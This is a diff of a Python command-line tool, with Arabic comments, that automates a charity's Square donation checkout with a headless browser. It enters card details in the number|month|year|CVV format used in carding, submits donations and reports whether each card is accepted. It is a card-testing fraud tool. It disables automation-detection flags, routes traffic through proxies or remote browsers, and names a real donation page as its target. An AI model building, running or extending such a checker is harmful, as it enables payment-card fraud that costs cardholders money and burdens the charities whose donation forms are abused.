@@ -1,10 +1,17 @@
+#!/usr/bin/env python3
 # ============================================================
-#  SquareChecker — Playwright-based (final, two-page flow)
+#  square_checker.py — أداة فحص Square مستقلة
+#  الاستخدام:
+#    python square_checker.py <url> <card>
+#  مثال:
+#    python square_checker.py https://www.flatheadrivers.org/donate-online 4272990000864939|07|31|980
 # ============================================================
 
 import asyncio
-import time
+import os
 import re
+import sys
+import time
 
 try:
     from playwright.async_api import async_playwright
@@ -13,12 +20,12 @@ except ImportError:
     async_playwright = None
     HAS_PLAYWRIGHT = False
 
-SQUARE_TEST_CARD = "4272990000864939|07|31|980"
+TEST_CARD = "4272990000864939|07|31|980"
 
 
 class SquareChecker:
     def __init__(self, target_url, timeout=150, headless=True,
-                 user_agent=None, proxy=None, debug=False):
+                 user_agent=None, proxy=None, debug=True):
         self.target_url = target_url
         self.timeout = timeout
         self.headless = headless
@@ -94,18 +101,30 @@ class SquareChecker:
                     "message": "playwright not installed"}
 
         exp_str = f"{int(exp_month):02d}{str(exp_year)[-2:]}"
+        ws_endpoint = os.environ.get("PLAYWRIGHT_WS_ENDPOINT")
 
         async with async_playwright() as pw:
-            launch_args = [
-                "--no-sandbox", "--disable-dev-shm-usage",
-                "--disable-blink-features=AutomationControlled",
-                "--disable-gpu", "--window-size=540,1170",
-            ]
-            launch_kwargs = {"headless": self.headless, "args": launch_args}
-            if self.proxy:
-                launch_kwargs["proxy"] = {"server": self.proxy}
+            if ws_endpoint:
+                self._log(f"connecting to remote browser: {ws_endpoint[:60]}")
+                browser = await pw.chromium.connect(ws_endpoint)
+            else:
+                launch_args = [
+                    "--no-sandbox",
+                    "--disable-setuid-sandbox",
+                    "--disable-dev-shm-usage",
+                    "--disable-gpu",
+                    "--disable-software-rasterizer",
+                    "--disable-extensions",
+                    "--single-process",
+                    "--no-zygote",
+                    "--disable-blink-features=AutomationControlled",
+                    "--window-size=540,1170",
+                ]
+                launch_kwargs = {"headless": self.headless, "args": launch_args}
+                if self.proxy:
+                    launch_kwargs["proxy"] = {"server": self.proxy}
+                browser = await pw.chromium.launch(**launch_kwargs)
 
-            browser = await pw.chromium.launch(**launch_kwargs)
             try:
                 ctx = await browser.new_context(
                     user_agent=self.ua,
@@ -146,7 +165,7 @@ class SquareChecker:
                                 timeout=self.timeout * 1000)
                 await page.wait_for_timeout(4000)
 
-                # ===== step 1: amount page =====
+                # step 1: amount page
                 amount_input = page.locator('#buyer-controlled-price')
                 if await amount_input.count():
                     self._log("amount page detected")
@@ -166,7 +185,6 @@ class SquareChecker:
                     if not clicked:
                         return {"ok": False, "status": "ERROR",
                                 "message": "checkout button not found"}
-                    # انتظر صفحة الدفع
                     self._log("waiting for payment page...")
                     try:
                         await page.wait_for_selector('input[name="email"]', timeout=20000)
@@ -176,36 +194,31 @@ class SquareChecker:
                                 "message": "payment page did not load"}
                     await page.wait_for_timeout(3000)
 
-                # ===== step 2: payment page =====
-                # fill email
+                # step 2: payment page
                 try:
                     await page.fill('input[name="email"]', email, timeout=8000)
                     self._log("email filled")
                 except Exception:
                     self._log("email not found")
 
-                # firstName
                 try:
                     await page.fill('input[name="firstName"]', first_name, timeout=5000)
                     self._log("firstName filled")
                 except Exception:
                     self._log("firstName not found")
 
-                # lastName
                 try:
                     await page.fill('input[name="lastName"]', last_name, timeout=5000)
                     self._log("lastName filled")
                 except Exception:
                     self._log("lastName not found")
 
-                # phone
                 try:
                     await page.fill('input[name="phone"]', phone, timeout=5000)
                     self._log("phone filled")
                 except Exception:
                     self._log("phone not found")
 
-                # mailing
                 try:
                     await page.fill('input[placeholder*="Mailing address" i]', mailing, timeout=5000)
                     self._log("mailing filled")
@@ -214,7 +227,6 @@ class SquareChecker:
 
                 await page.wait_for_timeout(1000)
 
-                # select payment card
                 try:
                     await page.check('input#squareCC', timeout=3000)
                     self._log("payment card selected")
@@ -223,7 +235,6 @@ class SquareChecker:
 
                 await page.wait_for_timeout(2000)
 
-                # find card iframe
                 card_frame = None
                 for _ in range(30):
                     for f in page.frames:
@@ -242,7 +253,6 @@ class SquareChecker:
 
                 self._log(f"card iframe: {card_frame.name or card_frame.url[:60]}")
 
-                # fill card fields
                 async def try_fill(selectors, value, label):
                     for sel in selectors:
                         try:
@@ -279,7 +289,6 @@ class SquareChecker:
 
                 await page.wait_for_timeout(2000)
 
-                # click Donate
                 submitted = False
                 for sel in [
                     'button.checkout-btn.place-order-button',
@@ -301,7 +310,6 @@ class SquareChecker:
                     return {"ok": False, "status": "ERROR",
                             "message": "submit button not found"}
 
-                # wait for result
                 result_text = ""
                 is_3ds = False
                 for i in range(60):
@@ -358,7 +366,8 @@ class SquareChecker:
 
     def check_card(self, ccx, email="buyer@example.com",
                    first_name="John", last_name="Doe",
-                   phone="2013644558", mailing="123 Main St, New York, NY 10001"):
+                   phone="2013644558",
+                   mailing="123 Main St, New York, NY 10001"):
         t0 = time.time()
 
         if not HAS_PLAYWRIGHT:
@@ -398,3 +407,40 @@ class SquareChecker:
         result["checkout_url"] = self.checkout_url
         result["elapsed"] = round(time.time() - t0, 2)
         return result
+
+
+# ============================================================
+#  main — أداة سطر أوامر
+# ============================================================
+def main():
+    if len(sys.argv) < 2:
+        print("Usage: python square_checker.py <url> [card]")
+        print("Example: python square_checker.py https://www.flatheadrivers.org/donate-online 4272990000864939|07|31|980")
+        sys.exit(1)
+
+    url = sys.argv[1]
+    card = sys.argv[2] if len(sys.argv) > 2 else TEST_CARD
+
+    if not url.startswith(("http://", "https://")):
+        print(f"Invalid URL: {url}")
+        sys.exit(1)
+
+    print(f"Checking: {url}")
+    print(f"Card:     {card}")
+    print("-" * 60)
+
+    sq = SquareChecker(url, debug=True, headless=True)
+    result = sq.check_card(card)
+
+    print("-" * 60)
+    print(f"Status:   {result.get('status')}")
+    print(f"Message:  {result.get('message')}")
+    print(f"Nonce:    {result.get('nonce') or '—'}")
+    print(f"Time:     {result.get('elapsed')}s")
+    print(f"Checkout: {result.get('checkout_url') or '—'}")
+    if result.get('raw_text'):
+        print(f"Raw:      {result.get('raw_text')[:300]}")
+
+
+if __name__ == "__main__":
+    main()
